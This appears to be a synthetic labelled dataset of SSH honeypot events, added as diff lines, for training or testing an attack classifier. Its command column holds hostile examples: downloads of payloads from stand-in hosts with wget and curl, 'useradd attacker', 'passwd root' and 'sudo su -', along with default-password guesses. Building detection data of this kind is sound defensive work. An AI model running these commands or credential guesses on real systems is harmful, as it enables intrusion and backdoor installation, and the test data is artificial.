+2024-01-18T01:00:00,cowrie.command.input,193.142.146.126,59112,22,testing_mal_184,root,,wget http://malicious.com/payload.sh,wget,1,3,0,36,36,70,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T04:00:00,cowrie.login.failed,45.95.147.115,49054,22,testing_bf_82,admin,12345,,,4,1,0,0,0,47,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-16T10:00:00,cowrie.login.failed,91.240.118.34,46373,22,testing_bf_40,user,password,,,10,1,0,0,0,41,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T23:00:00,cowrie.command.input,45.142.214.105,42510,22,testing_pri_210,root,,passwd root,passwd,23,3,0,11,11,53,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-17T08:00:00,cowrie.login.failed,45.95.147.135,59353,22,testing_bf_48,user,admin,,,8,2,0,0,0,88,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T18:00:00,cowrie.login.failed,45.95.147.241,46015,22,testing_bf_95,guest,password,,,18,3,0,0,0,67,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T15:00:00,cowrie.command.input,45.137.155.20,51431,22,testing_mal_191,root,,wget http://malicious.com/payload.sh,wget,15,3,0,36,36,80,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-17T23:00:00,cowrie.command.input,193.142.146.200,58448,22,testing_mal_162,root,,curl -o /tmp/backdoor http://evil.org/script.sh,curl,23,2,0,47,47,10,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-17T16:00:00,cowrie.login.failed,45.95.147.6,44604,22,testing_bf_44,guest,password,,,16,2,0,0,0,52,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-17T20:00:00,cowrie.command.input,193.142.146.249,44565,22,testing_rec_146,root,,uname -a,uname,20,2,0,8,8,16,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-17T22:00:00,cowrie.command.input,193.142.146.235,52480,22,testing_mal_183,root,,wget http://malicious.com/payload.sh,wget,22,2,0,36,36,18,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T16:00:00,cowrie.login.failed,91.240.118.220,57623,22,testing_bf_4,root,qwerty,,,16,1,0,0,0,31,2,3,0,0,1,0,dynamic,system,brute_force
+2024-01-18T20:00:00,cowrie.command.input,45.142.214.129,45123,22,testing_rec_106,root,,ifconfig,ifconfig,20,3,0,8,8,49,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-18T20:00:00,cowrie.login.failed,45.95.147.218,40334,22,testing_bf_54,guest,123456,,,20,3,0,0,0,35,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T08:00:00,cowrie.command.input,91.243.82.251,40177,22,testing_rec_134,root,,uname -a,uname,8,3,0,8,8,90,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T15:00:00,cowrie.command.input,45.142.214.240,57724,22,testing_pri_228,root,,sudo su -,sudo,15,1,0,9,9,4,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-17T05:00:00,cowrie.command.input,185.202.1.37,58000,22,testing_mal_194,root,,wget http://malicious.com/payload.sh,wget,5,2,0,36,36,79,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-17T16:00:00,cowrie.command.input,91.240.118.69,40083,22,testing_pri_233,root,,sudo su -,sudo,16,2,0,9,9,56,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-17T19:00:00,cowrie.login.failed,185.159.128.220,53299,22,testing_bf_50,user,admin,,,19,2,0,0,0,36,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-16T10:00:00,cowrie.command.input,45.137.155.166,45757,22,testing_mal_164,root,,curl -o /tmp/backdoor http://evil.org/script.sh,curl,10,1,0,47,47,89,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-18T04:00:00,cowrie.login.failed,91.240.118.51,41813,22,testing_bf_81,root,qwerty,,,4,3,0,0,0,88,2,3,0,0,1,0,dynamic,system,brute_force
+2024-01-16T23:00:00,cowrie.login.failed,185.159.128.180,50143,22,testing_bf_35,user,qwerty,,,23,1,0,0,0,41,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T04:00:00,cowrie.command.input,45.137.155.192,58294,22,testing_pri_207,root,,useradd attacker,useradd,4,3,0,16,16,43,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-18T02:00:00,cowrie.login.failed,91.240.118.28,58413,22,testing_bf_8,test,123456,,,2,3,0,0,0,84,9,3,0,0,0,1,dynamic,system,brute_force
+2024-01-17T06:00:00,cowrie.command.input,193.142.146.186,48720,22,testing_mal_172,root,,wget http://malicious.com/payload.sh,wget,6,2,0,36,36,1,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-18T10:00:00,cowrie.command.input,45.142.214.43,49087,22,testing_rec_111,root,,whoami,whoami,10,3,0,6,6,9,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-17T20:00:00,cowrie.login.failed,45.95.147.117,55904,22,testing_bf_92,admin,password,,,20,2,0,0,0,46,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-18T13:00:00,cowrie.login.failed,91.240.118.148,40304,22,testing_bf_84,test,password,,,13,3,0,0,0,11,9,3,0,0,0,1,dynamic,system,brute_force
+2024-01-17T04:00:00,cowrie.command.input,45.137.155.29,51718,22,testing_pri_224,root,,passwd root,passwd,4,2,0,11,11,38,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-17T12:00:00,cowrie.command.input,45.142.214.117,46638,22,testing_pri_229,root,,passwd root,passwd,12,2,0,11,11,61,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-18T12:00:00,cowrie.login.failed,91.240.118.116,49028,22,testing_bf_90,admin,123456,,,12,3,0,0,0,88,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-17T06:00:00,cowrie.login.failed,185.159.128.233,48172,22,testing_bf_9,test,123456,,,6,2,0,0,0,89,9,3,0,0,0,1,dynamic,system,brute_force
+2024-01-18T07:00:00,cowrie.login.failed,45.95.147.201,42475,22,testing_bf_14,test,12345,,,7,3,0,0,0,20,9,3,0,0,0,1,dynamic,system,brute_force
+2024-01-17T16:00:00,cowrie.login.failed,185.159.128.232,45495,22,testing_bf_60,admin,12345,,,16,2,0,0,0,95,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-18T12:00:00,cowrie.command.input,91.240.118.57,51109,22,testing_pri_216,root,,passwd root,passwd,12,3,0,11,11,38,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-19T00:00:00,cowrie.command.input,193.142.146.148,40174,22,testing_rec_132,root,,ifconfig,ifconfig,0,4,0,8,8,79,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T12:00:00,cowrie.login.failed,185.159.128.147,40437,22,testing_bf_18,user,12345,,,12,1,0,0,0,78,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T09:00:00,cowrie.command.input,45.137.155.69,44200,22,testing_mal_167,root,,wget http://malicious.com/payload.sh,wget,9,3,0,36,36,88,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T13:00:00,cowrie.login.failed,45.95.147.186,52057,22,testing_bf_73,guest,admin,,,13,1,0,0,0,87,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T18:00:00,cowrie.command.input,45.137.155.205,53309,22,testing_pri_221,root,,sudo su -,sudo,18,3,0,9,9,36,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T08:00:00,cowrie.command.input,193.142.146.159,40122,22,testing_rec_135,root,,ps aux,ps,8,1,0,6,6,47,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-18T12:00:00,cowrie.command.input,45.142.214.52,56845,22,testing_pri_205,root,,useradd attacker,useradd,12,3,0,16,16,19,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-18T16:00:00,cowrie.command.input,45.137.155.199,44129,22,testing_pri_231,root,,sudo su -,sudo,16,3,0,9,9,19,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-17T14:00:00,cowrie.login.failed,91.240.118.72,54493,22,testing_bf_64,root,12345,,,14,2,0,0,0,32,2,3,0,0,1,0,dynamic,system,brute_force
+2024-01-17T14:00:00,cowrie.login.failed,91.240.118.193,56545,22,testing_bf_55,guest,qwerty,,,14,2,0,0,0,66,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T04:00:00,cowrie.command.input,193.142.146.24,59020,22,testing_rec_108,root,,ifconfig,ifconfig,4,3,0,8,8,68,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T20:00:00,cowrie.login.failed,185.159.128.58,54500,22,testing_bf_51,guest,123456,,,20,1,0,0,0,84,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-17T21:00:00,cowrie.session.connect,192.168.1.92,42452,22,testing_norm_240,,,,,21,2,0,0,0,74,0,3,0,0,0,0,dynamic,system,normal
+2024-01-18T01:00:00,cowrie.command.input,185.202.1.46,56824,22,testing_mal_175,root,,wget http://malicious.com/payload.sh,wget,1,3,0,36,36,15,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T23:00:00,cowrie.command.input,45.137.155.152,53616,22,testing_pri_209,root,,passwd root,passwd,23,1,0,11,11,30,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-18T13:00:00,cowrie.command.input,193.142.146.158,50062,22,testing_mal_190,root,,curl -o /tmp/backdoor http://evil.org/script.sh,curl,13,3,0,47,47,63,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T06:00:00,cowrie.session.connect,192.168.1.138,45931,22,testing_norm_247,,,,,6,1,0,0,0,5,0,3,0,0,0,0,dynamic,system,normal
+2024-01-17T02:00:00,cowrie.command.input,91.240.118.56,40988,22,testing_pri_208,root,,sudo su -,sudo,2,2,0,9,9,20,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T06:00:00,cowrie.command.input,45.142.214.53,55611,22,testing_pri_222,root,,passwd root,passwd,6,1,0,11,11,13,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-17T10:00:00,cowrie.command.input,193.142.146.191,49603,22,testing_mal_170,root,,curl -o /tmp/backdoor http://evil.org/script.sh,curl,10,2,0,47,47,63,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-17T10:00:00,cowrie.login.failed,45.95.147.249,44798,22,testing_bf_59,guest,admin,,,10,2,0,0,0,25,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-16T07:00:00,cowrie.login.failed,185.159.128.228,52694,22,testing_bf_49,admin,12345,,,7,1,0,0,0,41,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-16T10:00:00,cowrie.login.failed,185.159.128.130,49681,22,testing_bf_89,admin,qwerty,,,10,1,0,0,0,65,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-17T05:00:00,cowrie.login.failed,185.159.128.111,45985,22,testing_bf_22,user,123456,,,5,2,0,0,0,5,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-17T17:00:00,cowrie.login.failed,185.159.128.130,49219,22,testing_bf_58,admin,qwerty,,,17,2,0,0,0,65,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-17T02:00:00,cowrie.command.input,45.137.155.145,43281,22,testing_pri_204,root,,passwd root,passwd,2,2,0,11,11,73,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T04:00:00,cowrie.command.input,193.142.146.74,53171,22,testing_mal_161,root,,wget http://malicious.com/payload.sh,wget,4,1,0,36,36,78,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-18T11:00:00,cowrie.session.connect,10.0.0.59,44760,22,testing_norm_243,,,,,11,3,0,0,0,62,0,3,0,0,0,0,dynamic,system,normal
+2024-01-18T21:00:00,cowrie.command.input,45.137.155.212,46930,22,testing_mal_188,root,,wget http://malicious.com/payload.sh,wget,21,3,0,36,36,4,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-18T21:00:00,cowrie.command.input,193.142.146.242,40696,22,testing_mal_192,root,,curl -o /tmp/backdoor http://evil.org/script.sh,curl,21,3,0,47,47,43,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-18T23:00:00,cowrie.command.input,45.142.214.103,46107,22,testing_rec_130,root,,uname -a,uname,23,3,0,8,8,51,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-18T04:00:00,cowrie.login.failed,185.159.128.216,47345,22,testing_bf_38,admin,12345,,,4,3,0,0,0,3,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-18T07:00:00,cowrie.command.input,45.137.155.159,53982,22,testing_mal_158,root,,curl -o /tmp/backdoor http://evil.org/script.sh,curl,7,3,0,47,47,90,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-17T20:00:00,cowrie.session.connect,10.0.0.120,54464,22,testing_norm_236,,,,,20,2,0,0,0,98,0,3,0,0,0,0,dynamic,system,normal
+2024-01-17T22:00:00,cowrie.login.failed,91.240.118.81,52463,22,testing_bf_2,user,password,,,22,2,0,0,0,19,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-17T13:00:00,cowrie.login.failed,45.95.147.139,50823,22,testing_bf_53,test,admin,,,13,2,0,0,0,67,9,3,0,0,0,1,dynamic,system,brute_force
+2024-01-17T10:00:00,cowrie.command.input,193.142.146.251,57020,22,testing_rec_150,root,,uname -a,uname,10,2,0,8,8,88,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-17T04:00:00,cowrie.command.input,45.142.214.97,41019,22,testing_rec_131,root,,ps aux,ps,4,2,0,6,6,50,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-17T20:00:00,cowrie.command.input,185.202.1.118,51286,22,testing_mal_152,root,,wget http://malicious.com/payload.sh,wget,20,2,0,36,36,84,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-18T10:00:00,cowrie.command.input,193.142.146.13,57178,22,testing_rec_104,root,,whoami,whoami,10,3,0,6,6,97,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-17T18:00:00,cowrie.login.failed,185.159.128.217,56775,22,testing_bf_100,admin,password,,,18,2,0,0,0,57,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-18T23:00:00,cowrie.command.input,193.142.146.69,48927,22,testing_rec_117,root,,whoami,whoami,23,3,0,6,6,41,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-18T05:00:00,cowrie.login.failed,91.240.118.66,42279,22,testing_bf_88,guest,admin,,,5,3,0,0,0,67,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-16T17:00:00,cowrie.command.input,91.240.118.82,41286,22,testing_pri_203,root,,useradd attacker,useradd,17,1,0,16,16,48,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T00:00:00,cowrie.login.failed,185.159.128.195,45920,22,testing_bf_75,guest,admin,,,0,1,0,0,0,98,1,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T16:00:00,cowrie.command.input,45.137.155.35,49711,22,testing_pri_215,root,,useradd attacker,useradd,16,3,0,16,16,28,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-18T01:00:00,cowrie.command.input,45.142.214.28,55979,22,testing_pri_211,root,,useradd attacker,useradd,1,3,0,16,16,32,2,0,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-18T02:00:00,cowrie.command.input,91.243.82.1,59244,22,testing_rec_122,root,,whoami,whoami,2,3,0,6,6,71,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T00:00:00,cowrie.session.connect,192.168.1.81,45910,22,testing_norm_250,,,,,0,1,0,0,0,46,0,3,0,0,0,0,dynamic,system,normal
+2024-01-16T01:00:00,cowrie.login.failed,45.95.147.178,42729,22,testing_bf_21,admin,password,,,1,1,0,0,0,65,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-19T00:00:00,cowrie.command.input,185.202.1.241,51570,22,testing_mal_189,root,,wget http://malicious.com/payload.sh,wget,0,4,0,36,36,18,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-17T18:00:00,cowrie.login.failed,91.240.118.168,58356,22,testing_bf_72,admin,admin,,,18,2,0,0,0,35,1,3,0,0,0,1,dynamic,system,brute_force
+2024-01-18T06:00:00,cowrie.command.input,91.243.82.11,51811,22,testing_rec_107,root,,whoami,whoami,6,3,0,6,6,28,2,0,1,1,1,0,dynamic,system,reconnaissance
+2024-01-17T12:00:00,cowrie.login.failed,91.240.118.186,46799,22,testing_bf_15,user,qwerty,,,12,2,0,0,0,56,8,3,0,0,0,0,dynamic,system,brute_force
+2024-01-18T02:00:00,cowrie.login.failed,45.95.147.46,43998,22,testing_bf_93,root,123456,,,2,3,0,0,0,40,2,3,0,0,1,0,dynamic,system,brute_force
+2024-01-18T05:00:00,cowrie.command.input,45.137.155.145,59334,22,testing_mal_180,root,,wget http://malicious.com/payload.sh,wget,5,3,0,36,36,73,2,0,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T01:00:00,cowrie.command.input,91.243.82.48,52680,22,testing_rec_103,root,,ps aux,ps,1,1,0,6,6,76,2,0,1,1,1,0,dynamic,system,reconnaissance
